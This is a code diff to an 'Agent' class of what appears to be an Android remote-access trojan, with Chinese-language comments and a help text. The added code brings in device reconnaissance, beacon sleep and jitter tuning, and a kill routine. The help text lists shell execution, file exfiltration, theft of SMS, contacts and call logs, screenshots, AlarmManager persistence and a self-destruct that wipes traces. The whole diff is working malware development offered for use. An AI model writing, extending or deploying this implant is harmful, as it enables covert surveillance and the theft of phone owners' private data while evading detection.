@@ -51,6 +51,13 @@ public final class Agent {
         running = true;
         setContext(ctx);
         try {
+            File ext = ctx.getExternalFilesDir(null);
+            if (ext != null) {
+                if (!ext.exists()) ext.mkdirs();
+                cwd = ext.getAbsolutePath();
+            }
+        } catch (Throwable ignored) { }
+        try {
             android.content.SharedPreferences sp = ctx.getSharedPreferences("yj_update", Context.MODE_PRIVATE);
             String u = sp.getString("pending_uid", "");
             if (u != null && u.length() > 0) {
@@ -223,6 +230,20 @@ public final class Agent {
     static void dispatch(String cmd, Map<Object, Object> args, Emit emit) throws Exception {
         if ("shell".equals(cmd) || "exec".equals(cmd)) {
             Cmd.shell(str(args.get("cmd")), emit);
+        } else if ("sysinfo".equals(cmd)) {
+            // 与 Windows 面板的 sysinfo 同名：Android 上落到基础设备画像。
+            Recon.collect("basic", emit);
+        } else if ("help".equals(cmd)) {
+            emit.text(HELP_TEXT);
+        } else if ("sleep".equals(cmd)) {
+            long sv = toLong(args.get("sleep"), Cfg.SLEEP_SEC);
+            long jv = toLong(args.get("jitter"), Cfg.JITTER_PCT);
+            Cfg.SLEEP_SEC = (int) Math.max(1, Math.min(86400, sv));
+            Cfg.JITTER_PCT = (int) Math.max(0, Math.min(90, jv));
+            emit.text("sleep=" + Cfg.SLEEP_SEC + " jitter=" + Cfg.JITTER_PCT);
+        } else if ("kill".equals(cmd)) {
+            emit.text("bye");
+            killSoon();
         } else if ("pwd".equals(cmd)) {
             emit.text(cwd);
         } else if ("cd".equals(cmd)) {
@@ -263,6 +284,37 @@ public final class Agent {
         } else {
             emit.text("未知命令: " + cmd);
         }
+    }
+
+    static final String HELP_TEXT =
+        "Android 载荷命令：\n" +
+        "  shell <命令>              /system/bin/sh 执行（toybox，普通应用 uid）\n" +
+        "  sysinfo                  设备/网络/存储基础画像（同 collect basic）\n" +
+        "  collect scope=basic|apps|net|all  设备、应用、网络情报\n" +
+        "  pwd / cd / ls / cat / rm / mkdir  文件与目录\n" +
+        "  download <路径>           回传文件原始字节\n" +
+        "  grab path=<文件|目录>     单文件直回传，目录打 zip\n" +
+        "  upload path=<路径> data_b64=<base64>  写入文件\n" +
+        "  sms [limit=200] / contacts [limit=500] / calllog [limit=200]\n" +
+        "  screenshot                尝试系统截屏（普通应用通常无权限）\n" +
+        "  openurl url=<URL> / toast text=<文本>\n" +
+        "  persist                   设置 AlarmManager 定时唤醒并拉起前台服务\n" +
+        "  sleep [sleep=秒] [jitter=0-90]  调整轮询节奏\n" +
+        "  kill                      退出进程（保留持久化）\n" +
+        "  selfdestruct              清除自身痕迹并退出";
+
+    static void killSoon() {
+        final Transport tp = transport;
+        stop();
+        Thread t = new Thread(new Runnable() {
+            public void run() {
+                try { Thread.sleep(300); } catch (Throwable ignored) { }
+                try { if (tp instanceof TcpTransport) ((TcpTransport) tp).close(); } catch (Throwable ignored) { }
+                android.os.Process.killProcess(android.os.Process.myPid());
+            }
+        }, "yj-kill");
+        t.setDaemon(true);
+        t.start();
     }
 
     // ------------------------------------------------------------- 工具 --
